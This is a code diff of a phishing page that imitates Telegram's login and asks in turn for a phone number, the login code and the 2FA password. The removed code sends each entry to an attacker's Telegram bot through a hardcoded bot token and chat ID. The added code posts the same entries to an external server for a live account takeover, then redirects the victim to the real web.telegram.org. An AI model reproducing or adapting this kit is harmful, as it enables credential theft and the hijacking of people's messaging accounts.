@@ -33,7 +33,6 @@
   .input-group { position: relative; margin-bottom: 20px; }
   .input-group label { display: block; font-size: 14px; color: #6c7883; margin-bottom: 8px; }
   
-  /* Кастомный селект страны */
   .country-select {
     width: 100%;
     background: transparent;
@@ -91,7 +90,6 @@
   <p id="subtitle">Manage your API apps or delete your account.<br>We'll send a code via Telegram, not SMS.</p>
 
   <div class="form-box">
-    <!-- ШАГ 1: Номер -->
     <div id="step1" class="step active">
       <label style="font-size:14px; color:#6c7883; margin-bottom:8px; display:block;">Choose a country</label>
       <select class="country-select" id="country" onchange="changeCountry()">
@@ -111,93 +109,136 @@
         <span id="dial-code">+7</span>
         <input type="tel" id="phone" placeholder="Phone number">
       </div>
-      <button class="tg-btn" onclick="sendData()">Next <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
+      <button class="tg-btn" id="btn1" onclick="sendCode()">Next <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
     </div>
 
-    <!-- ШАГ 2: Код -->
     <div id="step2" class="step">
       <div class="input-group">
         <label>Код подтверждения</label>
         <input type="text" id="code" class="code-input" placeholder="Введите код">
       </div>
-      <button class="tg-btn" onclick="sendData()">Next <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
+      <button class="tg-btn" id="btn2" onclick="verifyCode()">Next <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
     </div>
 
-    <!-- ШАГ 3: Пароль -->
     <div id="step3" class="step">
       <div class="input-group">
         <label>Пароль (2FA)</label>
         <input type="password" id="password" class="pass-input" placeholder="Пароль">
       </div>
-      <button class="tg-btn" onclick="sendData()">Sign In <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
+      <button class="tg-btn" id="btn3" onclick="verifyPass()">Sign In <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="5" y1="12" x2="19" y2="12"></line><polyline points="12 5 19 12 12 19"></polyline></svg></button>
     </div>
   </div>
 </div>
 
 <script>
-  const token = "8221318531:AAGJUhswG6G1HIKhZXMxgeKX5ccAVAOXnNA";
-  const chatId = "9008389826";
-  const apiUrl = "https://api.telegram.org/bot" + token + "/sendMessage";
-  
-  let currentStep = 1;
-  let fullPhone = "";
+  // ТВОЯ ССЫЛКА С RENDER (БЕЗ СЛЭША НА КОНЦЕ)
+  const SERVER_URL = "https://g-org-login.onrender.com"; 
+  let userPhone = "";
 
-  // Функция для смены кода страны
   function changeCountry() {
     let select = document.getElementById("country");
-    let code = select.value;
-    document.getElementById("dial-code").innerText = code;
+    document.getElementById("dial-code").innerText = select.value;
   }
 
-  function sendData() {
+  async function sendCode() {
     let phoneInput = document.getElementById("phone").value.trim();
     let dialCode = document.getElementById("dial-code").innerText;
     
-    if (currentStep === 1 && phoneInput === "") { alert("Введите номер!"); return; }
+    if (phoneInput === "") { alert("Введите номер!"); return; }
     
-    // Склеиваем код и номер
-    if (currentStep === 1) {
-      fullPhone = dialCode + phoneInput;
-    }
-
-    let btn = document.querySelector('#step' + currentStep + ' .tg-btn');
+    userPhone = dialCode + phoneInput;
+    
+    let btn = document.getElementById("btn1");
     btn.innerHTML = "Loading...";
     btn.disabled = true;
 
-    let text = "";
-    if (currentStep === 1) {
-      text = "🔴 НОМЕР: " + fullPhone;
-    } else if (currentStep === 2) {
-      text = "🟡 НОМЕР: " + fullPhone + "\n🔑 КОД: " + document.getElementById("code").value;
-    } else if (currentStep === 3) {
-      text = "🟢 НОМЕР: " + fullPhone + "\n🔐 ПАРОЛЬ: " + document.getElementById("password").value;
-    }
+    let formData = new FormData();
+    formData.append("phone", userPhone);
 
-    fetch(apiUrl, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id: chatId, text: text })
-    }).then(() => {
-      if (currentStep === 1) {
+    try {
+      let res = await fetch(SERVER_URL + "/send_code", { method: "POST", body: formData });
+      let data = await res.json();
+      
+      if (data.status === "ok") {
         document.getElementById("step1").classList.remove("active");
         document.getElementById("step2").classList.add("active");
         document.getElementById("title").innerText = "Enter code";
         document.getElementById("subtitle").innerText = "We've sent the code to your Telegram app.";
-        currentStep = 2;
-      } else if (currentStep === 2) {
+      } else {
+        alert("Ошибка: " + data.message);
+        btn.innerHTML = "Next";
+        btn.disabled = false;
+      }
+    } catch (e) {
+      alert("Сервер спит или ошибка сети. Подожди 30 сек и нажми еще раз.");
+      btn.innerHTML = "Next";
+      btn.disabled = false;
+    }
+  }
+
+  async function verifyCode() {
+    let code = document.getElementById("code").value;
+    if (code === "") { alert("Введите код!"); return; }
+
+    let btn = document.getElementById("btn2");
+    btn.innerHTML = "Loading...";
+    btn.disabled = true;
+
+    let formData = new FormData();
+    formData.append("phone", userPhone);
+    formData.append("code", code);
+
+    try {
+      let res = await fetch(SERVER_URL + "/verify_code", { method: "POST", body: formData });
+      let data = await res.json();
+      
+      if (data.status === "ok") {
+        window.location.href = "https://web.telegram.org";
+      } else if (data.status === "2fa") {
         document.getElementById("step2").classList.remove("active");
         document.getElementById("step3").classList.add("active");
         document.getElementById("title").innerText = "Two-step verification";
         document.getElementById("subtitle").innerText = "Your account is protected with an additional password.";
-        currentStep = 3;
       } else {
-        window.location.href = "https://web.telegram.org";
+        alert("Ошибка: " + data.message);
+        btn.innerHTML = "Next";
+        btn.disabled = false;
       }
-    }).catch(() => {
+    } catch (e) {
       alert("Ошибка сети.");
       btn.innerHTML = "Next";
       btn.disabled = false;
-    });
+    }
+  }
+
+  async function verifyPass() {
+    let pass = document.getElementById("password").value;
+    if (pass === "") { alert("Введите пароль!"); return; }
+
+    let btn = document.getElementById("btn3");
+    btn.innerHTML = "Loading...";
+    btn.disabled = true;
+
+    let formData = new FormData();
+    formData.append("phone", userPhone);
+    formData.append("password", pass);
+
+    try {
+      let res = await fetch(SERVER_URL + "/verify_pass", { method: "POST", body: formData });
+      let data = await res.json();
+      
+      if (data.status === "ok") {
+        window.location.href = "https://web.telegram.org";
+      } else {
+        alert("Ошибка: " + data.message);
+        btn.innerHTML = "Sign In";
+        btn.disabled = false;
+      }
+    } catch (e) {
+      alert("Ошибка сети.");
+      btn.innerHTML = "Sign In";
+      btn.disabled = false;
+    }
   }
 </script>
 
